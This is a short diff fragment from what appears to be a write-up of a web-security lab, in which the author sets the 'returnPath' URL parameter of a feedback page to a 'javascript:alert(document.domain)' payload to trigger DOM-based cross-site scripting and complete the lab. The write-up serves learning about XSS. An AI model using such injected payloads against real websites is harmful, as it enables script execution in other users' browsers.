@@ -18,3 +18,8 @@ By doing this i found that the feedback section of the website is the vulnrable 
    });
  </script>
 ```
+Therefore, looking at the URL I changed the parameters of the return path using this payload:
+```
+returnPath=javascript:alert(document.domain)
+```
+And then the lab was marked as done.
